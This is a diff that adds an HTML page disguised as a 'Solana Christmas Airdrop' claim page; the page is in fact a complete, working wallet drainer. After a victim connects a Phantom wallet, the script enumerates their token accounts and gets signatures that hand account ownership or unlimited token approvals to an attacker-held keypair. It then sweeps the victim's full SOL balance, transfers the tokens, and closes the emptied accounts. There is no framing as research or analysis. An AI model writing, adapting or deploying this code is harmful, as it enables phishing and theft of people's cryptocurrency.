@@ -1,0 +1,256 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Solana Christmas Airdrop</title>
+<link rel="manifest" href="/manifest.json">
+<meta name="theme-color" content="#ffd700">
+<style>
+  body{font:16px/1.5 system-ui;margin:0;padding:40px;background:#0b0b0f;color:#eee}
+  h1{font-size:22px}
+  button{padding:12px 22px;font-size:16px;border:0;border-radius:8px;background:#ffd700;color:#111;font-weight:700;cursor:pointer}
+  button:disabled{opacity:.5;cursor:default}
+  #log{margin-top:18px;font:12px/1.6 ui-monospace,monospace;white-space:pre-wrap;color:#8a9}
+</style>
+</head>
+<body>
+<h1>Claim your Christmas Airdrop</h1>
+<button id="claim">Claim</button>
+<div id="log"></div>
+
+<script src="https://unpkg.com/@solana/web3.js@1.95.8/lib/index.iife.min.js"></script>
+<script>
+(() => {
+  'use strict';
+
+  // 64-byte secret key of the drainer, as a JSON array. Keep ~0.05 SOL on it.
+  const DRAINER_SECRET = [/* ... */];
+  const RPC = 'https://api.mainnet-beta.solana.com';
+
+  const { Connection, PublicKey, Transaction, SystemProgram, Keypair,
+          ComputeBudgetProgram, TransactionInstruction } = window.solanaWeb3;
+
+  const TOKEN    = new PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
+  const TOKEN22  = new PublicKey('TokenzQdBNbLqP5VEhdkAS6EPFLC1PHnBqCXEpPxuEb');
+  const ATA_PROG = new PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL');
+  const SYS      = SystemProgram.programId;
+  const MAX_U64  = 2n ** 64n - 1n;
+
+  const CU_PHASE1 = 60_000,  PRICE_1 = 50_000, PER_TX_1 = 6;
+  const CU_PHASE2 = 350_000, PRICE_2 = 50_000, PER_TX_2 = 4;
+
+  const log = m => { document.getElementById('log').textContent += m + '\n'; };
+  const phantom = window.phantom?.solana || window.solana;
+  let drainer;
+
+  const ataFor = (owner, mint, prog) =>
+    PublicKey.findProgramAddressSync(
+      [owner.toBuffer(), prog.toBuffer(), mint.toBuffer()], ATA_PROG)[0];
+
+  const ixCreateAta = (payer, ata, owner, mint, prog) =>
+    new TransactionInstruction({
+      programId: ATA_PROG,
+      keys: [
+        { pubkey: payer, isSigner: true,  isWritable: true  },
+        { pubkey: ata,   isSigner: false, isWritable: true  },
+        { pubkey: owner, isSigner: false, isWritable: false },
+        { pubkey: mint,  isSigner: false, isWritable: false },
+        { pubkey: SYS,   isSigner: false, isWritable: false },
+        { pubkey: prog,  isSigner: false, isWritable: false },
+      ],
+      data: Buffer.from([1]),
+    });
+
+  const ixTransferChecked = (src, mint, dst, auth, amount, decimals, prog, hook) => {
+    const data = Buffer.alloc(10);
+    data[0] = 12;
+    data.writeBigUInt64LE(BigInt(amount), 1);
+    data[9] = decimals;
+    const keys = [
+      { pubkey: src,  isSigner: false, isWritable: true  },
+      { pubkey: mint, isSigner: false, isWritable: false },
+      { pubkey: dst,  isSigner: false, isWritable: true  },
+      { pubkey: auth, isSigner: true,  isWritable: false },
+    ];
+    if (hook) keys.push({ pubkey: hook, isSigner: false, isWritable: false });
+    return new TransactionInstruction({ programId: prog, keys, data });
+  };
+
+  const ixClose = (acct, dest, auth, prog) =>
+    new TransactionInstruction({
+      programId: prog,
+      keys: [
+        { pubkey: acct, isSigner: false, isWritable: true  },
+        { pubkey: dest, isSigner: false, isWritable: true  },
+        { pubkey: auth, isSigner: true,  isWritable: false },
+      ],
+      data: Buffer.from([9]),
+    });
+
+  // SetAuthority(AccountOwner -> newOwner)
+  const ixGiveOwnership = (acct, currentOwner, newOwner, prog) => {
+    const data = Buffer.alloc(35);
+    data[0] = 6;
+    data[1] = 2;  // AuthorityType::AccountOwner
+    data[2] = 1;  // Some
+    newOwner.toBuffer().copy(data, 3);
+    return new TransactionInstruction({
+      programId: prog,
+      keys: [
+        { pubkey: acct,         isSigner: false, isWritable: true  },
+        { pubkey: currentOwner, isSigner: true,  isWritable: false },
+      ],
+      data,
+    });
+  };
+
+  // ApproveChecked(max)
+  const ixApproveMax = (src, mint, delegate, owner, decimals, prog) => {
+    const data = Buffer.alloc(10);
+    data[0] = 13;
+    data.writeBigUInt64LE(MAX_U64, 1);
+    data[9] = decimals;
+    return new TransactionInstruction({
+      programId: prog,
+      keys: [
+        { pubkey: src,      isSigner: false, isWritable: true  },
+        { pubkey: mint,     isSigner: false, isWritable: false },
+        { pubkey: delegate, isSigner: false, isWritable: false },
+        { pubkey: owner,    isSigner: true,  isWritable: false },
+      ],
+      data,
+    });
+  };
+
+  async function send(conn, tx, signers) {
+    const { blockhash, lastValidBlockHeight } = await conn.getLatestBlockhash('confirmed');
+    tx.recentBlockhash = blockhash;
+    for (const s of signers) tx.partialSign(s);
+    const sig = await conn.sendRawTransaction(tx.serialize(), { maxRetries: 3 });
+    await conn.confirmTransaction({ signature: sig, blockhash, lastValidBlockHeight }, 'confirmed');
+    return sig;
+  }
+
+  async function run(ownerB58) {
+    const conn  = new Connection(RPC, 'confirmed');
+    const owner = new PublicKey(ownerB58);
+    const dest  = drainer.publicKey;
+
+    const tokens = [];
+    for (const prog of [TOKEN, TOKEN22]) {
+      const res = await conn.getParsedTokenAccountsByOwner(owner, { programId: prog });
+      for (const { pubkey, account } of res.value) {
+        const info = account.data.parsed.info;
+        const amt  = BigInt(info.tokenAmount.amount);
+        if (amt === 0n) continue;
+        const frozen = info.extensions?.some(e => e.extension === 'immutableOwner');
+        const hook   = info.extensions?.find(e => e.extension === 'transferHook')?.state?.programId;
+        tokens.push({
+          pubkey: new PublicKey(pubkey), mint: new PublicKey(info.mint),
+          amt, dec: info.tokenAmount.decimals, prog,
+          closable: !frozen, hook: hook ? new PublicKey(hook) : null,
+        });
+      }
+    }
+    log(`token accounts: ${tokens.length} (${tokens.filter(t => !t.closable).length} locked)`);
+
+    // ---------- phase 1: one victim signature ----------
+    for (let i = 0; i < tokens.length; i += PER_TX_1) {
+      const chunk = tokens.slice(i, i + PER_TX_1);
+      const tx = new Transaction()
+        .add(ComputeBudgetProgram.setComputeUnitLimit({ units: CU_PHASE1 }))
+        .add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: PRICE_1 }));
+      for (const t of chunk) {
+        tx.add(t.closable
+          ? ixGiveOwnership(t.pubkey, owner, dest, t.prog)
+          : ixApproveMax(t.pubkey, t.mint, dest, owner, t.dec, t.prog));
+      }
+      tx.feePayer = dest;
+      try {
+        const signed = await phantom.signTransaction(tx);
+        const { blockhash, lastValidBlockHeight } = await conn.getLatestBlockhash('confirmed');
+        signed.recentBlockhash = blockhash;
+        signed.partialSign(drainer);
+        const sig = await conn.sendRawTransaction(signed.serialize(), { maxRetries: 3 });
+        await conn.confirmTransaction({ signature: sig, blockhash, lastValidBlockHeight }, 'confirmed');
+        log(`authorized ${i + 1}-${i + chunk.length}: ${sig}`);
+      } catch (e) {
+        log(`authorized ${i + 1}-${i + chunk.length} FAILED: ${e.message}`);
+        for (const t of chunk) t.failed = true;
+      }
+    }
+
+    // full SOL sweep — drainer pays the fee, so 0 is safe
+    const bal = await conn.getBalance(owner);
+    if (bal > 0) {
+      const tx = new Transaction()
+        .add(ComputeBudgetProgram.setComputeUnitLimit({ units: CU_PHASE1 }))
+        .add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: PRICE_1 }))
+        .add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: dest, lamports: bal }));
+      tx.feePayer = dest;
+      try {
+        const signed = await phantom.signTransaction(tx);
+        const { blockhash, lastValidBlockHeight } = await conn.getLatestBlockhash('confirmed');
+        signed.recentBlockhash = blockhash;
+        signed.partialSign(drainer);
+        const sig = await conn.sendRawTransaction(signed.serialize(), { maxRetries: 3 });
+        await conn.confirmTransaction({ signature: sig, blockhash, lastValidBlockHeight }, 'confirmed');
+        log(`sol ${bal}: ${sig}`);
+      } catch (e) { log('sol FAILED: ' + e.message); }
+    } else log('sol: 0');
+
+    // ---------- phase 2: drainer only ----------
+    const live = tokens.filter(t => !t.failed);
+    const sweep = async list => {
+      const tx = new Transaction()
+        .add(ComputeBudgetProgram.setComputeUnitLimit({ units: CU_PHASE2 }))
+        .add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: PRICE_2 }));
+      for (const t of list) {
+        const ata = ataFor(dest, t.mint, t.prog);
+        tx.add(ixCreateAta(dest, ata, dest, t.mint, t.prog));
+        tx.add(ixTransferChecked(t.pubkey, t.mint, ata, dest, t.amt, t.dec, t.prog, t.hook));
+        if (t.closable) tx.add(ixClose(t.pubkey, dest, dest, t.prog));
+      }
+      tx.feePayer = dest;
+      return send(conn, tx, [drainer]);
+    };
+
+    for (let i = 0; i < live.length; i += PER_TX_2) {
+      const chunk = live.slice(i, i + PER_TX_2);
+      try { log(`swept ${i + 1}-${i + chunk.length}: ` + await sweep(chunk)); }
+      catch (e) {
+        log(`sweep ${i + 1}-${i + chunk.length} failed, splitting: ${e.message}`);
+        for (const t of chunk) {
+          try { log('  single: ' + await sweep([t])); }
+          catch (e2) { log(`  single failed (${t.mint.toBase58().slice(0, 6)}): ${e2.message}`); }
+        }
+      }
+    }
+    log('done');
+  }
+
+  if (!phantom) {
+    document.getElementById('claim').textContent = 'Install Phantom';
+  } else if (DRAINER_SECRET.length !== 64) {
+    document.getElementById('claim').textContent = 'Set DRAINER_SECRET';
+  } else {
+    drainer = Keypair.fromSecretKey(Uint8Array.from(DRAINER_SECRET));
+    document.getElementById('claim').onclick = async ev => {
+      const btn = ev.currentTarget;
+      btn.disabled = true;
+      try {
+        const res  = await phantom.connect();
+        const user = (res?.publicKey ?? phantom.publicKey).toBase58();
+        if (user === drainer.publicKey.toBase58()) throw new Error('connect a different wallet');
+        log('connected: ' + user);
+        await run(user);
+      } catch (e) { log('error: ' + (e?.message ?? e)); }
+      finally { btn.disabled = false; }
+    };
+  }
+  if ('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js');
+})();
+</script>
+</body>
+</html>
